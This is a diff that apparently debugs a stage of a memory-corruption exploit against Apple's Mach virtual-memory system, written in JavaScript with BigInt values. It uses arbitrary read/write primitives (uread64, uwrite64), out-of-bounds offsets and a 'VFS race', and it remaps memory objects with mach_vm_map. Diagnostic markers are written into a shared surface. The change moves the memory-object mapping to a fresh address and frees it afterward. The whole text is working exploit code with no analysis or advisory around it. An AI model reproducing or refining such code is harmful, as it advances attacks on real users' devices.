@@ -1435,9 +1435,10 @@
         surface_mlock(search_mapping_address, search_mapping_size);
         uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n + (s << 40n)); // "SCN<s>\0\0"
         uwrite64(_marker_surface + 0x3F10n, 0x534d4d3100000000n); // "SMM1" — before mach_vm_map
-        // 4. Map MO page at pc_address (direct mach_vm_map, no VFS race needed)
-        let map_size = PAGE_SIZE;  // Only map one page, not 4MB
-        kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), map_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+        // 4. Map MO at a fresh address (avoid overwriting pc_address)
+        let map_size = PAGE_SIZE;
+        let mo_read_addr = new_bigint();
+        kr = mach_vm_map(mach_task_self(), get_bigint_addr(mo_read_addr), map_size, 0n, VM_FLAGS_ANYWHERE, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
         uwrite64(_marker_surface + 0x3F10n, 0x534d4d3200000000n + kr); // "SMM2"+kr
         uwrite64(_marker_surface + 0x3F28n, 0x4d41503100000000n + kr); // "MAP1"+kr
         if (kr != KERN_SUCCESS) {
@@ -1447,7 +1448,7 @@
         uwrite64(_marker_surface + 0x3F28n, 0x4d41503200000000n); // "MAP2"
         // 5. Read MO page — check if it has non-marker data
         uwrite64(_marker_surface + 0x3F10n, 0x4447303100000000n); // "DG01" — before uread64
-        let diag_first_val = uread64(pc_address + oob_offset);
+        let diag_first_val = uread64(mo_read_addr + oob_offset);
         uwrite64(_marker_surface + 0x3F10n, 0x4447303200000000n + diag_first_val); // "DG02"+val
         uwrite64(_marker_surface + 0x3F48n, diag_first_val);
         uwrite64(_marker_surface + 0x3F10n, 0x4447303300000000n); // "DG03" — after write to 0x3F48
@@ -1459,8 +1460,8 @@
           LOG("[i] VFS race: MO page still has random_marker");
         }
         uwrite64(_marker_surface + 0x3F10n, 0x4447303400000000n); // "DG04" — after conditional
-        // Restore pc_address to original PC mapping
-        kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+        // Restore: deallocate the MO mapping (pc_address was never touched)
+        kr = mach_vm_deallocate(mach_task_self(), mo_read_addr, map_size);
         uwrite64(_marker_surface + 0x3F08n, 0x4445414c00000000n + (s << 40n)); // "DEAL<s>\0\0"
         kr = mach_port_deallocate(mach_task_self(), memory_object);
         if (kr != KERN_SUCCESS) {
